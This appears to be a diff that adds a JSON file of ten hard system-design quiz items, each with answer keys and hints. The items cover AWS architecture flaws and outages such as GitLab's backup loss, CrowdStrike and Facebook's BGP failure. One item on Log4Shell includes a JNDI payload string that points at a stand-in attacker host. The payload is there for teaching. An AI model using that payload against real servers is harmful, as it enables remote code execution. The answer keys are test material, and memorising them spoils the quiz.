@@ -1,0 +1,312 @@
+[
+  {
+    "id": "hard_001",
+    "difficulty": "hard",
+    "type": "diagram",
+    "language": "system-design",
+    "title": "The Fragile API",
+    "body": "A team deployed the following AWS architecture for a web API handling user uploads and background processing. Under sustained load they observe random 502 errors, slow response times, and occasional data loss on uploaded files. Identify the architectural flaw(s).",
+    "code_snippet": null,
+    "diagram": "assets/hard_001.svg",
+    "answer_key": "The ECS services run only a single container instance with no auto-scaling, causing 502s when it crashes. S3 versioning is disabled, causing data loss on overwrites.",
+    "accepted_answers": [
+      "ECS has no auto-scaling and runs a single container",
+      "S3 versioning is disabled causing data loss",
+      "single container instance with no redundancy",
+      "no auto-scaling on ECS services",
+      "both ECS scaling and S3 versioning are flawed"
+    ],
+    "hints": [
+      "Look at the ECS service labels — what does '×1' tell you about resilience?",
+      "High availability requires redundancy — what happens if that single container crashes?",
+      "The 502 errors occur when the ALB has no healthy targets to route to",
+      "ECS services should define a minimum desired task count greater than 1",
+      "Auto-scaling policies should be attached so containers scale with traffic load",
+      "Now look at the RDS label — what does 'Single AZ, no replica' mean for availability?",
+      "A database failure in Single AZ with no replica takes the entire app offline with no automatic failover",
+      "Shift focus to S3 — what does 'No versioning enabled' mean when two clients write the same filename?",
+      "Without S3 versioning, any overwrite permanently destroys the previous file — there is no recovery",
+      "All three services share one flaw: no redundancy and no recovery path — what single principle connects them, and what would you change in each?"
+    ],
+    "tags": ["ECS", "auto-scaling", "S3", "high-availability", "AWS"]
+  },
+  {
+    "id": "hard_002",
+    "difficulty": "hard",
+    "type": "diagram",
+    "language": "system-design",
+    "title": "The Lambda Connection Flood",
+    "body": "A startup built a REST API on AWS Lambda behind API Gateway. The Lambda function connects directly to an RDS Postgres instance. During traffic spikes the team observes connection timeouts and database errors, yet CPU and memory on both Lambda and RDS remain low. Identify the architectural flaw.",
+    "code_snippet": null,
+    "diagram": "assets/hard_002.svg",
+    "answer_key": "Lambda opens a new database connection on every invocation. Under concurrent load this exhausts RDS max_connections, causing timeouts. The fix is to place RDS Proxy between Lambda and RDS to pool and reuse connections.",
+    "accepted_answers": [
+      "Lambda opens a new connection per invocation exhausting max_connections",
+      "no connection pooling between Lambda and RDS",
+      "need RDS Proxy for connection pooling",
+      "RDS connection limit exceeded under concurrent Lambda invocations",
+      "each Lambda invocation opens its own database connection"
+    ],
+    "hints": [
+      "Lambda is stateless — what happens to a database connection when a Lambda execution context is recycled?",
+      "Think about what occurs when 500 Lambda functions invoke simultaneously",
+      "Each Lambda invocation opens its own connection — there is no connection reuse by default",
+      "RDS Postgres has a hard limit on max_connections based on instance size",
+      "Low CPU does not mean the database is healthy — connections are a separate resource",
+      "The bottleneck is not compute, it is the number of concurrent open connections",
+      "AWS has a managed service specifically designed to sit between Lambda and RDS",
+      "RDS Proxy maintains a warm pool of connections and multiplexes Lambda invocations onto them",
+      "Without RDS Proxy, every spike exhausts the connection pool even on an undersized workload",
+      "AWS offers a managed service designed to sit between serverless compute and relational databases to solve exactly this problem — what does it do?"
+    ],
+    "tags": ["Lambda", "RDS", "connection-pooling", "RDS-Proxy", "AWS"]
+  },
+  {
+    "id": "hard_003",
+    "difficulty": "hard",
+    "type": "diagram",
+    "language": "system-design",
+    "title": "The Read-Only Failover",
+    "body": "A team runs a multi-region active-passive setup. Route 53 is configured with a failover routing policy. During a primary region outage, Route 53 fails over but users still cannot reach the application. Identify the flaw.",
+    "code_snippet": null,
+    "diagram": "assets/hard_003.svg",
+    "answer_key": "The RDS instance in the secondary region is a read replica, not a promoted writable instance. After failover the application connects to a read-only database and all write operations fail. The fix is to promote the replica or use Aurora Global Database.",
+    "accepted_answers": [
+      "RDS read replica not promoted to writable instance",
+      "secondary database is read-only after failover",
+      "replica needs to be promoted",
+      "should use Aurora Global Database for automatic promotion",
+      "write operations fail because replica is read-only"
+    ],
+    "hints": [
+      "Route 53 failover is working correctly — DNS is resolving to the secondary region",
+      "The secondary ECS cluster is healthy and accepting traffic",
+      "Focus on the data layer in the secondary region",
+      "A read replica can serve SELECT queries but will reject INSERT, UPDATE, and DELETE",
+      "When the primary RDS goes down, the replica does not automatically become writable",
+      "Promotion of a read replica to a standalone instance must be triggered manually unless Aurora is used",
+      "The application is likely throwing errors like 'cannot execute INSERT in a read-only transaction'",
+      "Aurora Global Database supports automatic promotion with an RPO of under 1 second",
+      "Standard RDS read replicas require manual intervention to promote after a regional failover",
+      "The replica needs to change roles after failover — what must happen to it before the application can perform writes?"
+    ],
+    "tags": ["multi-region", "RDS", "read-replica", "failover", "Route53"]
+  },
+  {
+    "id": "hard_004",
+    "difficulty": "hard",
+    "type": "diagram",
+    "language": "system-design",
+    "title": "The Duplicate Pipeline",
+    "body": "A data pipeline ingests events via Kinesis Data Streams, processes them in a Lambda consumer, and writes results to DynamoDB. The team notices that some events are processed multiple times causing duplicate records. CloudWatch shows no Lambda errors or retries. Identify the architectural flaw.",
+    "code_snippet": null,
+    "diagram": "assets/hard_004.svg",
+    "answer_key": "The Lambda consumer does not implement idempotency checks. Kinesis guarantees at-least-once delivery so duplicate records appear during shard rebalancing or retry scenarios. The fix is to use a DynamoDB conditional write or store a processed event ID to deduplicate.",
+    "accepted_answers": [
+      "no idempotency check on Lambda consumer",
+      "Kinesis at-least-once delivery causes duplicates without deduplication",
+      "should use conditional write with sequence number as idempotency key",
+      "Lambda writes unconditionally allowing duplicates",
+      "missing deduplication logic for at-least-once delivery"
+    ],
+    "hints": [
+      "Lambda is not throwing errors — the duplicates are not caused by retries on failure",
+      "Focus on the delivery guarantee of Kinesis Data Streams",
+      "Kinesis provides at-least-once delivery, not exactly-once",
+      "During shard splits, merges, or consumer restarts, the same record can be delivered more than once",
+      "The Lambda function writes to DynamoDB unconditionally on every invocation",
+      "An idempotent consumer produces the same result whether it processes a message once or many times",
+      "DynamoDB supports conditional writes that can reject an item if it already exists",
+      "Each Kinesis record has a unique sequence number that can be used as a deduplication key",
+      "Storing processed sequence numbers allows the consumer to skip already-seen records",
+      "The consumer needs a way to recognize it has already processed a record — what unique property of each Kinesis record could serve as that identifier?"
+    ],
+    "tags": ["Kinesis", "Lambda", "DynamoDB", "idempotency", "at-least-once"]
+  },
+  {
+    "id": "hard_005",
+    "difficulty": "hard",
+    "type": "diagram",
+    "language": "system-design",
+    "title": "The Stale CDN",
+    "body": "A team serves a React SPA from S3 via CloudFront. After deploying a new frontend build, some users still see the old version for hours. Users in the same city report different versions of the app. Identify the architectural flaw.",
+    "code_snippet": null,
+    "diagram": "assets/hard_005.svg",
+    "answer_key": "CloudFront edge caches are serving stale assets because no cache invalidation is triggered on deployment. Each edge location holds its own cached copy with a long TTL. The fix is to run a CloudFront invalidation after every S3 deploy, or use content-hashed filenames.",
+    "accepted_answers": [
+      "no CloudFront cache invalidation on deploy",
+      "stale CDN cache with long TTL",
+      "should run invalidation after S3 deploy",
+      "use content-hashed filenames as cache keys",
+      "edge locations serving old cached files after deploy"
+    ],
+    "hints": [
+      "The S3 bucket has the correct new files — the source of truth is up to date",
+      "Users in different cities are hitting different CloudFront edge locations",
+      "Each edge location caches objects independently based on TTL",
+      "Think about what happens to cached objects in a CDN when the origin is updated",
+      "CloudFront does not automatically detect when an S3 object has changed",
+      "A cached object stays at the edge until its TTL expires or it is explicitly invalidated",
+      "Long TTLs improve performance but mean stale content persists after a deploy",
+      "CloudFront provides an API to invalidate specific paths or wildcard patterns",
+      "An alternative is to use content-hashed filenames so each deploy produces new cache keys",
+      "After deploying new files to S3, the edge caches have no idea the origin changed — what are two strategies to ensure users get fresh content?"
+    ],
+    "tags": ["CloudFront", "CDN", "caching", "S3", "deployment"]
+  },
+  {
+    "id": "hard_006",
+    "difficulty": "hard",
+    "type": "concept",
+    "language": "system-design",
+    "title": "The Celebrity Who Broke the Server",
+    "body": "A social media platform works perfectly for millions of regular users. But whenever a single celebrity posts a photo, the servers become unresponsive within seconds. CPU spikes, queues back up, and the notification system collapses. Regular traffic resumes normally once the spike passes. The engineering team has already scaled horizontally — adding more servers did not help. What is the architectural problem?",
+    "code_snippet": null,
+    "diagram": null,
+    "answer_key": "This is the Thundering Herd problem caused by fan-out at scale. When a celebrity posts, millions of followers trigger simultaneous notifications, cache invalidations, and database queries at the exact same moment. Horizontal scaling does not help because all servers get hit at once. The fix requires fan-out queue sharding and tiered caching.",
+    "accepted_answers": [
+      "thundering herd",
+      "fan-out problem",
+      "simultaneous cache invalidation",
+      "celebrity fan-out at scale",
+      "write amplification from high-follower accounts"
+    ],
+    "hints": [
+      "The problem only happens with one specific type of user — what is different about a celebrity's account?",
+      "Adding more servers didn't help — that means the bottleneck isn't capacity, it's something about the timing",
+      "Think about what happens the moment a post is published — how many operations are triggered simultaneously?",
+      "Can those operations be spread out over time rather than all firing at once?",
+      "Look up fan-out on write vs fan-out on read — which strategy protects against this spike?",
+      "Queue sharding can distribute the notification workload across time rather than all at once",
+      "Tiered caching absorbs read spikes without hitting the database for every follower",
+      "Twitter and Instagram both faced this exact problem — their solutions involved pre-computing feeds",
+      "The key insight is that you cannot treat a celebrity account the same as a regular user account",
+      "The solution involves treating high-follower and low-follower accounts differently at the architecture level — what would that separation look like?"
+    ],
+    "tags": ["thundering-herd", "fan-out", "caching", "scalability"]
+  },
+  {
+    "id": "hard_007",
+    "difficulty": "hard",
+    "type": "concept",
+    "language": "system-design",
+    "title": "The Backup That Was Never There",
+    "body": "On January 31, 2017, a GitLab engineer accidentally deleted the production database during a late-night maintenance operation. The team immediately went to restore from backups — and discovered the backup system had silently failed months earlier. 300GB of customer data was permanently lost. The backup system had been configured, monitored, and had never raised an alert. What systemic failures led to this outcome?",
+    "code_snippet": null,
+    "diagram": null,
+    "answer_key": "The backup system had a misconfiguration that caused it to silently fail — it never actually wrote backups but also never alerted anyone. The team had never validated that backups could be restored. Untested backups are not backups — backup systems must be regularly restored in staging to verify they actually work.",
+    "accepted_answers": [
+      "backups were never tested or validated",
+      "silent backup failure with no alerting",
+      "unvalidated backup system",
+      "backup misconfiguration never alerted",
+      "untested disaster recovery"
+    ],
+    "hints": [
+      "The backup system was configured and running — why did no one know it wasn't working?",
+      "Having a backup process is different from having working backups — what would have caught this gap?",
+      "Think about the difference between monitoring that a backup job ran vs monitoring that the backup can be restored",
+      "What is a restore drill and why does it matter?",
+      "If you never test restoring a backup, you don't actually have a backup — you have a process that might work",
+      "Monitoring should alert on the absence of a successful backup, not just on job failure",
+      "A misconfigured silent failure is often worse than a loud failure that gets fixed immediately",
+      "GitLab's post-mortem became a famous example of how not to handle disaster recovery",
+      "The human error was inevitable — the systemic failure was having no safety net beneath it",
+      "What recurring practice would have revealed that the backup system was broken long before a real disaster struck?"
+    ],
+    "tags": ["disaster-recovery", "backup-validation", "silent-failure", "runbooks"]
+  },
+  {
+    "id": "hard_008",
+    "difficulty": "hard",
+    "type": "concept",
+    "language": "system-design",
+    "title": "The Log That Executed Code",
+    "body": "In December 2021, security researchers discovered a critical vulnerability in Apache Log4j — one of the most widely used Java logging libraries — that allowed attackers to execute arbitrary code on any server that logged a user-controlled string. A username, a search query, or a User-Agent header was all that was needed. What is the root architectural flaw in Log4j that made this possible?",
+    "code_snippet": "// Example payload in a username field:\n${jndi:ldap://attacker.com/exploit}\n\n// Log4j would evaluate this as:\nlogger.info(\"User logged in: \" + username);",
+    "diagram": null,
+    "answer_key": "Log4j supported JNDI lookups inside log messages, allowing it to dynamically load and execute remote Java classes. It treated user-controlled input as executable instructions rather than inert data. The root flaw is conflating data and code — a logging library should never execute logic embedded in the strings it logs.",
+    "accepted_answers": [
+      "log4j evaluated user input as code",
+      "JNDI lookup executed from log messages",
+      "data treated as executable instruction",
+      "conflating data and code in logger",
+      "user input executed via JNDI lookup"
+    ],
+    "hints": [
+      "A logging library's job is to record strings — what should it never do with the content of those strings?",
+      "The ${...} syntax in Log4j triggered a lookup — what does it mean for a library to support lookups in log messages?",
+      "If the logging library treated every logged string as pure data with no interpretation, would this vulnerability be possible?",
+      "Think about the principle of least privilege — should a logger have the ability to make network calls?",
+      "What is the difference between data and executable instructions, and why does it matter in security?",
+      "The attacker only needed their input to be logged anywhere in the application",
+      "JNDI allows Java to load objects from remote servers — why is that dangerous in a logger?",
+      "This vulnerability affected millions of servers because Log4j is used in almost every Java application",
+      "The fix was to disable JNDI lookups in log messages entirely — the feature should never have existed",
+      "The vulnerability exists because the logger interprets content instead of treating it as inert text — what fundamental security principle does this violate?"
+    ],
+    "tags": ["Log4Shell", "code-injection", "input-sanitization", "JNDI", "data-vs-code"]
+  },
+  {
+    "id": "hard_009",
+    "difficulty": "hard",
+    "type": "concept",
+    "language": "system-design",
+    "title": "The Update That Bricked Millions of Machines",
+    "body": "On July 19, 2024, millions of Windows machines worldwide began crashing with a Blue Screen of Death simultaneously. Airlines grounded flights. Banks went offline. Hospitals diverted patients. The cause was a routine content update from a cybersecurity vendor. The update file was only a few kilobytes. What systemic failures in the update pipeline caused one of the largest IT outages in history?",
+    "code_snippet": null,
+    "diagram": null,
+    "answer_key": "CrowdStrike pushed a defective update to its Falcon sensor which runs at kernel level on Windows. A crash in kernel space causes an unrecoverable BSOD. The update was deployed to all machines simultaneously with no staged rollout and no automated rollback. Recovery required manual intervention on each machine.",
+    "accepted_answers": [
+      "no staged rollout deployed to all machines at once",
+      "kernel level driver crashed causing unrecoverable BSOD",
+      "simultaneous global deployment with no canary",
+      "no automated rollback on crash detection",
+      "kernel space update with no blast radius isolation"
+    ],
+    "hints": [
+      "The Falcon sensor runs at Ring 0 — the kernel level — why does this make a crash worse than a user space crash?",
+      "The update was pushed to every machine in the world at the same time — what deployment strategy would have caught this first?",
+      "Recovery required manual access to each machine — what automated safeguard could have allowed self-recovery?",
+      "Think about blast radius — how many machines should a single update touch before being validated?",
+      "A canary deployment would have exposed the bug on 1% of machines before global rollout",
+      "Kernel space means no safety net — a crash there takes down the entire OS, not just the application",
+      "The irony is that a security product designed to protect systems caused the largest single IT outage in history",
+      "What is the difference between a content update and a software update in terms of risk?",
+      "Even content updates that bypass full QA pipelines should have staged rollout and automatic rollback",
+      "What deployment practice would have limited the blast radius so that only a small percentage of machines were exposed before the bug was caught?"
+    ],
+    "tags": ["staged-rollout", "kernel-space", "blast-radius", "CrowdStrike", "disaster-recovery"]
+  },
+  {
+    "id": "hard_010",
+    "difficulty": "hard",
+    "type": "concept",
+    "language": "system-design",
+    "title": "The Configuration Change That Locked Out Everyone",
+    "body": "On October 4, 2021, Facebook, Instagram, WhatsApp, and Messenger all went offline globally for over 7 hours. A routine maintenance operation on backbone routers triggered the outage. What made it especially catastrophic was that Facebook's own engineers were also locked out of internal tools and had to physically travel to data centers to fix it. What architectural decisions led to this?",
+    "code_snippet": null,
+    "diagram": null,
+    "answer_key": "A faulty BGP configuration change caused Facebook's DNS servers to be withdrawn from the internet. The cascade worsened because Facebook's internal authentication and tooling infrastructure also depended on the same BGP routes — meaning engineers lost access to the systems needed to fix the problem. The core issue was insufficient blast radius isolation between the product and recovery tooling.",
+    "accepted_answers": [
+      "BGP misconfiguration withdrew DNS routes",
+      "internal tools on same infrastructure as product",
+      "no blast radius isolation between product and recovery tools",
+      "DNS withdrawn via BGP change",
+      "internal auth depended on same failed infrastructure"
+    ],
+    "hints": [
+      "The BGP change took down external traffic — but why did internal tools also stop working?",
+      "If your recovery tools use the same infrastructure as what you're trying to recover, what happens during an outage?",
+      "What should have been isolated or independent to allow engineers to respond even when the main product is down?",
+      "BGP is the protocol that tells the internet how to route traffic — what happens when those routes disappear?",
+      "Facebook's DNS servers became unreachable, so no one could resolve facebook.com to an IP address",
+      "The engineers' laptops used Facebook's own auth systems to log in — those were also down",
+      "Out-of-band access means having a way to reach your systems that doesn't depend on those same systems",
+      "Physical access to data centers was the only option because all remote access paths were broken",
+      "This is a classic case of a single failure taking out both the product and the recovery mechanism",
+      "What kind of access path would have let engineers reach the infrastructure even when the primary network and all services on it were down?"
+    ],
+    "tags": ["BGP", "blast-radius", "infrastructure-isolation", "DNS", "cascading-failure"]
+  }
+]
